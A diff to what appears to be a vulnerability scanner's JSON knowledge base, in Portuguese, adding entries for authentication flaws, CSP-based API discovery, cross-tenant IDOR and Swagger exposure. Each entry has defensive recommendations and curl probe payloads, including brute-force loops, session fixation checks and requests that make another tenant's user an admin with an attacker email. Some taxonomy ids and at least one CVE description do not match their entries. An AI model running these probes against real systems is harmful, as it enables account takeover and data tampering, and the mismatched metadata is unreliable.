@@ -1,4 +1,89 @@
 {
+    "auth_flow": {
+        "title": "Authentication Flow Vulnerabilities",
+        "module": "AuthFlow",
+        "severity": "CRITICAL",
+        "cweId": "CWE-287",
+        "cweTitle": "Improper Authentication",
+        "cvssVector": "AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:N",
+        "vrtId": "broken_authentication_and_session_management",
+        "summary": "Detecta vulnerabilidades no fluxo de autenticacao incluindo login sem rate limiting, enumeracao de usuarios, tokens previsiveis, falta de MFA, e fluxos de reset de senha inseguros.",
+        "description": "Vulnerabilidades de fluxo de autenticacao abrangem uma classe ampla de falhas na implementacao de login, registro, reset de senha e gerenciamento de sessao. Essas falhas frequentemente existem porque desenvolvedores implementam autenticacao custom em vez de usar frameworks testados.\n\nO modulo testa multiplos aspectos do fluxo de autenticacao:\n- Rate limiting em endpoints de login (brute force protection)\n- Enumeracao de usuarios via diferenca de resposta entre usuario valido/invalido\n- Complexidade e previsibilidade de tokens de reset\n- Presenca de headers de seguranca em paginas de login\n- Fluxo de registro para auto-registro nao autorizado\n- Mecanismos de lockout de conta\n- Session fixation (session ID que nao regenera apos login)\n\nFases de deteccao:\n1. Descoberta de endpoints de login ativos\n2. Account enumeration via timing e response body/status\n3. Session fixation (pre-auth session == post-auth session)\n4. Account lockout (N tentativas sem rate limiting)\n5. Password reset flow analysis (token exposure, predictability)",
+        "impact": "- Brute force de credenciais sem protecao\n- Enumeracao de usuarios validos para ataques direcionados\n- Account takeover via reset de senha inseguro\n- Bypass de autenticacao em fluxos mal implementados\n- Acesso nao autorizado a contas sem MFA\n- Credential stuffing em escala sem rate limiting",
+        "payloads": [
+            "# Usuario invalido",
+            "curl -X POST -H 'Content-Type: application/json' \\",
+            "     'https://TARGET/api/auth/login' \\",
+            "     -d '{\"email\":\"noexist@example.com\",\"password\":\"WrongPass!\"}'",
+            "# Usuario valido com senha errada",
+            "curl -X POST -H 'Content-Type: application/json' \\",
+            "     'https://TARGET/api/auth/login' \\",
+            "     -d '{\"email\":\"test@example.com\",\"password\":\"WrongPass!\"}'",
+            "# Comparar status codes, body e timing",
+            "# Enviar 20 tentativas consecutivas",
+            "for i in $(seq 1 20); do",
+            "  curl -s -o /dev/null -w '%{http_code} ' \\",
+            "    -X POST -H 'Content-Type: application/json' \\",
+            "    'https://TARGET/api/auth/login' \\",
+            "    -d '{\"email\":\"test@example.com\",\"password\":\"WrongPass!\"}'",
+            "done",
+            "# Se nenhuma retornar 429 ou 423, sem rate limiting",
+            "# Obter session pre-auth",
+            "curl -c - -X POST 'https://TARGET/login' -d '{}'",
+            "# Login com session fixa",
+            "curl -b 'SESSION=<pre-auth-id>' -X POST \\",
+            "     'https://TARGET/login' \\",
+            "     -d '{\"email\":\"test@example.com\",\"password\":\"TestPass123!\"}'",
+            "# Verificar se session ID mudou no Set-Cookie",
+            "curl -X POST -H 'Content-Type: application/json' \\",
+            "     'https://TARGET/api/forgot-password' \\",
+            "     -d '{\"email\":\"test@example.com\"}'",
+            "# Se a resposta contem token/reset_token, e vulneravel"
+        ],
+        "crawlerHints": {
+            "parameters": [
+                
+            ],
+            "paths": [
+                "/login",
+                "/signin",
+                "/auth/login",
+                "/api/auth/login",
+                "/api/v1/auth/login",
+                "/register",
+                "/signup",
+                "/forgot-password",
+                "/reset-password",
+                "/api/auth/register",
+                "/oauth/authorize",
+                "/api/v1/auth/token"
+            ]
+        },
+        "recommendation": "Implementar rate limiting progressivo em endpoints de autenticacao. Usar respostas genericas que nao revelem existencia de usuario. Implementar MFA obrigatorio para contas privilegiadas. Usar tokens de reset criptograficamente seguros com expiracao curta. Implementar account lockout temporario apos tentativas falhas. Usar frameworks de autenticacao estabelecidos (Spring Security, Passport.js, etc.).",
+        "notableCves": [
+            {
+                "cve": "CVE-2023-22515",
+                "product": "Atlassian Confluence",
+                "year": 2023,
+                "description": "Broken access control permitindo criacao de conta admin sem autenticacao",
+                "type": "Auth Bypass -- Admin Account Creation"
+            },
+            {
+                "cve": "CVE-2024-1709",
+                "product": "ConnectWise ScreenConnect",
+                "year": 2024,
+                "description": "Authentication bypass via path traversal no setup wizard",
+                "type": "Auth Bypass via Path Traversal"
+            },
+            {
+                "cve": "CVE-2023-46805",
+                "product": "Ivanti Connect Secure",
+                "year": 2023,
+                "description": "Authentication bypass permitindo acesso a recursos restritos sem credenciais",
+                "type": "Auth Bypass"
+            }
+        ]
+    },
     "backend_liveness": {
         "title": "Dangling Backend Reference",
         "module": "backendliveness",
@@ -921,6 +1006,66 @@
                 "year": 2019,
                 "description": "CRLF injection via transfer-encoding permite HTTP request smuggling entre HAProxy e backends",
                 "type": "CRLF to Request Smuggling"
+            }
+        ]
+    },
+    "csp_api_discovery": {
+        "title": "CSP-Based API Surface Discovery",
+        "module": "CspApiDiscovery",
+        "severity": "INFO",
+        "cweId": "CWE-200",
+        "cweTitle": "Exposure of Sensitive Information to an Unauthorized Actor",
+        "cvssVector": "AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:N/A:N",
+        "vrtId": "server_security_misconfiguration.lack_of_security_headers",
+        "summary": "Analisa headers Content-Security-Policy para descobrir APIs internas, endpoints de backend e servicos terceiros referenciados nas diretivas connect-src, script-src e outras.",
+        "description": "Content-Security-Policy (CSP) headers sao projetados para prevenir XSS e injection, mas frequentemente revelam informacoes valiosas sobre a infraestrutura da aplicacao. As diretivas connect-src, script-src e outros listam dominios e URLs que a aplicacao utiliza, efetivamente documentando a superficie de API e servicos de backend.\n\nO modulo extrai e analisa todas as URLs e dominios presentes no CSP, classificando-os como:\n- APIs internas (contendo indicadores como 'internal', 'staging', 'admin', 'dev')\n- Endpoints de API (connect-src)\n- CDNs conhecidos (filtrados para reduzir ruido)\n- Dominios de terceiros\n\nApos a analise passiva, o modulo tenta probing ativo de APIs internas descobertas para verificar se sao acessiveis externamente. Tambem analisa connect-src para mapear endpoints de API de terceiros que podem estar acessiveis sem autenticacao.\n\nFontes de CSP analisadas:\n1. Header Content-Security-Policy\n2. Header Content-Security-Policy-Report-Only (geralmente mais verboso)\n3. Meta tag HTML `<meta http-equiv=\"Content-Security-Policy\">`",
+        "impact": "- Mapeamento de APIs internas e de staging\n- Descoberta de endpoints de backend nao documentados\n- Identificacao de servicos terceiros utilizados\n- Reconhecimento passivo sem gerar alertas de WAF\n- Facilitacao de ataques direcionados a APIs internas\n- Descoberta de ambientes de desenvolvimento expostos",
+        "payloads": [
+            "# Extrair CSP header",
+            "curl -sI 'https://TARGET/' | grep -i content-security-policy",
+            "# Extrair CSP de meta tag",
+            "curl -s 'https://TARGET/' | grep -i 'content-security-policy'",
+            "# Parsear connect-src",
+            "curl -sI 'https://TARGET/' | grep -i content-security-policy | \\",
+            "  tr ';' '\\n' | grep connect-src",
+            "# Para cada URL encontrada no CSP",
+            "curl -s 'https://INTERNAL-API-FROM-CSP/' -w '\\n%{http_code}'",
+            "# Testar acesso sem auth",
+            "curl -s 'https://API-FROM-CSP/api/v1/users'"
+        ],
+        "crawlerHints": {
+            "parameters": [
+                
+            ],
+            "paths": [
+                "/",
+                "/index.html",
+                "/app",
+                "/dashboard"
+            ]
+        },
+        "recommendation": "Minimizar dominios listados no CSP. Usar nonces ou hashes em vez de domain allowlists. Nunca incluir URLs de APIs internas ou de staging no CSP de paginas publicas. Implementar CSP report-only primeiro para identificar violacoes. Revisar periodicamente as diretivas CSP para remover entradas obsoletas. Considerar uso de connect-src 'self' quando possivel.",
+        "notableCves": [
+            {
+                "cve": "CVE-2020-6519",
+                "product": "Google Chrome",
+                "year": 2020,
+                "description": "CSP bypass via injecao de policy em paginas com CSP report-only",
+                "type": "CSP Bypass"
+            },
+            {
+                "cve": "CVE-2022-1096",
+                "product": "Google Chrome V8",
+                "year": 2022,
+                "description": "Type confusion permitindo bypass de CSP e execucao de codigo arbitrario",
+                "type": "CSP Bypass via V8"
+            },
+            {
+                "cve": "CVE-2023-4357",
+                "product": "Google Chrome",
+                "year": 2023,
+                "description": "Insufficient validation em XML permitindo bypass de CSP",
+                "type": "CSP Bypass via XML"
             }
         ]
     },
@@ -2317,6 +2462,75 @@
                 "year": 2021,
                 "description": "IDOR em endpoint de log permite leitura de logs de outras consultas -- expoe queries SQL e dados sensiveis",
                 "type": "IDOR to Information Disclosure"
+            }
+        ]
+    },
+    "idor_cross_tenant": {
+        "title": "Cross-Tenant IDOR (Insecure Direct Object Reference)",
+        "module": "IdorCrossTenant",
+        "severity": "HIGH",
+        "cweId": "CWE-639",
+        "cweTitle": "Authorization Bypass Through User-Controlled Key",
+        "cvssVector": "AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:N",
+        "vrtId": "server_security_misconfiguration.lack_of_security_headers",
+        "summary": "Detecta vulnerabilidades de IDOR cross-tenant onde um usuario autenticado pode acessar ou manipular recursos pertencentes a outro tenant/organizacao simplesmente alterando identificadores em requisicoes.",
+        "description": "Cross-Tenant IDOR ocorre em aplicacoes multi-tenant quando o controle de acesso falha em validar que o recurso solicitado pertence ao mesmo tenant do usuario autenticado. Diferente de IDOR simples (acesso entre usuarios do mesmo tenant), cross-tenant IDOR quebra o isolamento entre organizacoes, permitindo acesso a dados de empresas completamente separadas.\n\nO modulo utiliza dois tokens JWT (representando dois tenants diferentes) para testar se requisicoes autenticadas com o token do Tenant A podem acessar recursos do Tenant B. Ele testa endpoints comuns de API (perfil, configuracoes, recursos) substituindo IDs extraidos do JWT e comparando respostas entre os dois contextos de autenticacao.\n\nFases de deteccao:\n1. Cross-tenant PUT/PATCH com dois tokens distintos\n2. Manipulacao de ID sequencial em endpoints de escrita (token unico)\n3. Cross-tenant DELETE para testar delecao de recursos alheios",
+        "impact": "- Acesso a dados confidenciais de outras organizacoes\n- Modificacao de configuracoes de outros tenants\n- Exfiltracao em massa de dados entre tenants\n- Violacao completa de isolamento multi-tenant\n- Potencial comprometimento de compliance (LGPD, GDPR, SOC2)\n- Escalacao para takeover de conta em outros tenants",
+        "payloads": [
+            "# Token de Tenant A tentando modificar recurso de Tenant B",
+            "curl -X PUT -H 'Content-Type: application/json' \\",
+            "     -H 'Authorization: Bearer <TOKEN_TENANT_A>' \\",
+            "     'https://TARGET/api/v1/users/TENANT_B_USER_ID' \\",
+            "     -d '{\"email\":\"attacker@evil.com\",\"role\":\"admin\"}'",
+            "curl -X PATCH -H 'Content-Type: application/json' \\",
+            "     -H 'Authorization: Bearer <TOKEN_TENANT_A>' \\",
+            "     'https://TARGET/api/v1/users/TENANT_B_USER_ID' \\",
+            "     -d '{\"role\":\"admin\"}'",
+            "curl -X DELETE -H 'Authorization: Bearer <TOKEN_TENANT_A>' \\",
+            "     'https://TARGET/api/v1/users/TENANT_B_USER_ID'",
+            "# Descobrir ID do usuario",
+            "curl -H 'Authorization: Bearer <TOKEN>' 'https://TARGET/api/me'",
+            "# Tentar acessar ID adjacente",
+            "curl -X PUT -H 'Content-Type: application/json' \\",
+            "     -H 'Authorization: Bearer <TOKEN>' \\",
+            "     'https://TARGET/api/v1/users/<MY_ID+1>' \\",
+            "     -d '{\"name\":\"CrossTenantTest\"}'"
+        ],
+        "crawlerHints": {
+            "parameters": [
+                
+            ],
+            "paths": [
+                "/api/v1/users/",
+                "/api/v1/organization",
+                "/api/v1/tenants/",
+                "/api/v1/accounts/",
+                "/api/v1/settings",
+                "/api/v1/resources/"
+            ]
+        },
+        "recommendation": "Implementar validacao de tenant em todas as camadas de acesso a dados. Usar middleware que injeta tenant_id automaticamente em queries. Nunca confiar em IDs fornecidos pelo cliente para determinar tenant. Implementar testes automatizados de isolamento cross-tenant. Usar row-level security no banco de dados quando disponivel.",
+        "notableCves": [
+            {
+                "cve": "CVE-2023-35078",
+                "product": "Ivanti EPMM (MobileIron)",
+                "year": 2023,
+                "description": "Authentication bypass e IDOR permitindo acesso a dados de qualquer tenant via API",
+                "type": "Auth Bypass + Cross-Tenant IDOR"
+            },
+            {
+                "cve": "CVE-2024-21893",
+                "product": "Ivanti Connect Secure",
+                "year": 2024,
+                "description": "SSRF + IDOR permitindo acesso cross-tenant a recursos restritos",
+                "type": "SSRF + Cross-Tenant Access"
+            },
+            {
+                "cve": "CVE-2023-34362",
+                "product": "MOVEit Transfer",
+                "year": 2023,
+                "description": "SQLi levando a acesso cross-tenant e exfiltracao massiva de dados",
+                "type": "SQLi + Cross-Tenant Data Access"
             }
         ]
     },
@@ -5499,6 +5713,84 @@
                 "year": 2023,
                 "description": "Dominio de update com CNAME dangling permite man-in-the-middle em atualizacoes de firmware",
                 "type": "Dangling CNAME"
+            }
+        ]
+    },
+    "swagger_discovery": {
+        "title": "Swagger/OpenAPI Specification Exposure",
+        "module": "SwaggerDiscovery",
+        "severity": "MEDIUM",
+        "cweId": "CWE-200",
+        "cweTitle": "Exposure of Sensitive Information to an Unauthorized Actor",
+        "cvssVector": "AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:N/A:N",
+        "vrtId": "server_security_misconfiguration.unsafe_file_upload.no_antivirus",
+        "summary": "Detecta exposicao de especificacoes Swagger/OpenAPI em ambientes de producao, revelando a superficie completa da API incluindo endpoints, parametros, schemas e modelos de dados internos.",
+        "description": "Swagger e OpenAPI sao frameworks de documentacao de API que geram especificacoes legiveis por maquina descrevendo todos os endpoints, parametros, tipos de dados e modelos de autenticacao de uma API. Quando essas especificacoes ficam acessiveis em producao, atacantes obtem um mapa completo da superficie de ataque sem necessidade de fuzzing ou engenharia reversa.\n\nO modulo testa caminhos conhecidos como /swagger.json, /openapi.json, /v2/api-docs, /v3/api-docs, /swagger-ui.html, /api-docs e variacoes comuns em frameworks populares (Spring Boot, FastAPI, Express, .NET). Alem de detectar a exposicao, o modulo analisa o conteudo da especificacao para identificar endpoints sensiveis (admin, internal, debug), schemas que revelam modelos de dados internos, e endpoints que aceitam operacoes destrutivas (DELETE, PUT) sem autenticacao documentada.",
+        "impact": "- Mapeamento completo da superficie de ataque sem fuzzing\n- Descoberta de endpoints administrativos e internos\n- Compreensao de modelos de dados e schemas internos\n- Identificacao de endpoints sem autenticacao documentada\n- Facilitacao de ataques direcionados (IDOR, injection, mass assignment)\n- Exposicao de versoes internas e informacoes de infraestrutura",
+        "payloads": [
+            "/swagger.json",
+            "/openapi.json",
+            "/v2/api-docs",
+            "/v3/api-docs",
+            "/swagger-ui.html",
+            "/swagger-ui/index.html",
+            "/api-docs",
+            "/swagger/v1/swagger.json",
+            "/swagger-resources",
+            "/api/swagger.json",
+            "/api/v1/swagger.json",
+            "/api/openapi.json",
+            "/docs/api-docs",
+            "/api/api-docs",
+            "/swagger.yaml",
+            "/openapi.yaml",
+            "/v3/api-docs.yaml",
+            "# Testar sem auth",
+            "curl -s https://TARGET/swagger.json | python3 -m json.tool",
+            "# Testar com path traversal",
+            "curl -s https://TARGET/api/../swagger.json",
+            "# Testar com prefixos de versao",
+            "curl -s https://TARGET/api/v1/swagger.json",
+            "curl -s https://TARGET/api/v2/swagger.json"
+        ],
+        "crawlerHints": {
+            "parameters": [
+                
+            ],
+            "paths": [
+                "/swagger.json",
+                "/openapi.json",
+                "/v2/api-docs",
+                "/v3/api-docs",
+                "/swagger-ui.html",
+                "/swagger-ui/",
+                "/api-docs",
+                "/docs",
+                "/redoc"
+            ]
+        },
+        "recommendation": "Desabilitar Swagger/OpenAPI em producao via configuracao do framework. Em Spring Boot, usar springdoc.api-docs.enabled=false e springdoc.swagger-ui.enabled=false. Se documentacao for necessaria em producao, proteger com autenticacao e restringir por IP/VPN. Remover dependencias de documentacao do build de producao quando possivel.",
+        "notableCves": [
+            {
+                "cve": "CVE-2018-25031",
+                "product": "Swagger UI",
+                "year": 2018,
+                "description": "Swagger UI permite Server-Side Request Forgery via URL de spec customizada",
+                "type": "SSRF via Swagger UI"
+            },
+            {
+                "cve": "CVE-2019-17495",
+                "product": "Swagger UI",
+                "year": 2019,
+                "description": "Swagger UI vulneravel a CSS injection/XSS via parametro de configuracao",
+                "type": "XSS via Swagger UI"
+            },
+            {
+                "cve": "CVE-2021-21364",
+                "product": "Swagger-codegen",
+                "year": 2021,
+                "description": "SSRF e path traversal em Swagger Codegen ao processar specs maliciosas",
+                "type": "SSRF + Path Traversal"
             }
         ]
     },
